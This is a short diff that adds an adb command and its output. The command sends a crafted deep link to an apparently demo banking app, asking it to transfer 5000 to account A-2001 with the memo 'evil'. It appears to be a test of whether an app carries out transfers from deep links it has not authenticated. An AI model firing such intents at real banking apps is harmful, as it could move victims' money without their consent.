@@ -1,0 +1,8 @@
+adb shell 'am start -W -a android.intent.action.VIEW -c android.intent.category.BROWSABLE -d '"'"'bankdemo://transfer?to=A-2001&amount=5000&memo=evil'"'"''
+Starting: Intent { act=android.intent.action.VIEW cat=[android.intent.category.BROWSABLE] dat=bankdemo://transfer/... }
+Status: ok
+LaunchState: COLD
+Activity: android/com.android.internal.app.ResolverActivity
+TotalTime: 1105
+WaitTime: 1270
+Complete
